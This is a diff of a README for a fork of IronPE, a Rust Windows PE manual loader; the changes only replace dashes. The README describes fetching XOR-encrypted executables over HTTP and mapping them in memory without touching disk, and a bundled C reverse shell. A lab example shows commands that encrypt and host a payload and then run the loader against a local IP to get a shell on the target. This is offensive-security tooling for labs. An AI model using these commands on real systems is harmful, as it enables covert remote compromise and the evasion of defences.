@@ -1,4 +1,4 @@
-# IronPE — Windows PE manual loader, extended with remote fetching
+# IronPE - Windows PE manual loader, extended with remote fetching
 
 A minimal Windows PE manual loader written in Rust (x86 + x64), created by [**ISSAC (iss4cf0ng)**](https://github.com/iss4cf0ng/IronPE). This fork, maintained by [@Knowntonone](https://github.com/Knowntonone), extends it with remote payload fetching.
 
@@ -10,17 +10,17 @@ A minimal Windows PE manual loader written in Rust (x86 + x64), created by [**IS
 - x86 and x64 PE support
 
 **Fork additions (Knowntonone):**
-- `--remote` — fetch a PE over HTTP(S) and manual-map it directly from memory (no disk touch)
-- `--remote-enc <url> <key_hex>` — same, but the payload is single-byte XOR encrypted
+- `--remote` - fetch a PE over HTTP(S) and manual-map it directly from memory (no disk touch)
+- `--remote-enc <url> <key_hex>` - same, but the payload is single-byte XOR encrypted
 - Automatic x86/x64 detection from the PE header before choosing a loader
-- `custom_revshell/` — minimal custom Winsock reverse shell in C, used as the mapping test payload
+- `custom_revshell/` - minimal custom Winsock reverse shell in C, used as the mapping test payload
 - Icon embedding via `build.rs` + `winres`
 
 ## Requirements
 
 - Windows 10 / 11
-- Rust toolchain — MSVC (Visual Studio Build Tools) or MinGW (`rustup`)
-- Python 3 — only for the encryption helper script
+- Rust toolchain - MSVC (Visual Studio Build Tools) or MinGW (`rustup`)
+- Python 3 - only for the encryption helper script
 
 ## Build
 
@@ -47,7 +47,7 @@ An x64 PE can only be loaded by the x64 build and vice versa; `--remote` / `--re
 ### Serving an encrypted payload (lab example)
 
 ```bash
-# 1. XOR-encrypt any PE (key 0x77 here — must match the key passed to --remote-enc)
+# 1. XOR-encrypt any PE (key 0x77 here - must match the key passed to --remote-enc)
 python custom_revshell/encrypt.py payload.exe payload.enc 77
 
 # 2. Host it
@@ -63,13 +63,13 @@ IronPE.exe --remote-enc http://192.168.1.10:8080/payload.enc 77
 
 ![Remote fetch](assets/remote_fetch_revshell.png)
 
-Interactive shell on the target — the payload never touched disk:
+Interactive shell on the target - the payload never touched disk:
 
 ![Mapped shell](assets/mapped_shell_filesystem.png)
 
 ## Credits & license
 
-All core loader work is by **[ISSAC (iss4cf0ng)](https://github.com/iss4cf0ng/IronPE)** (MIT — see LICENSE). Remote-fetching additions by [@Knowntonone](https://github.com/Knowntonone), same license.
+All core loader work is by **[ISSAC (iss4cf0ng)](https://github.com/iss4cf0ng/IronPE)** (MIT - see LICENSE). Remote-fetching additions by [@Knowntonone](https://github.com/Knowntonone), same license.
 
 ## Disclaimer
 
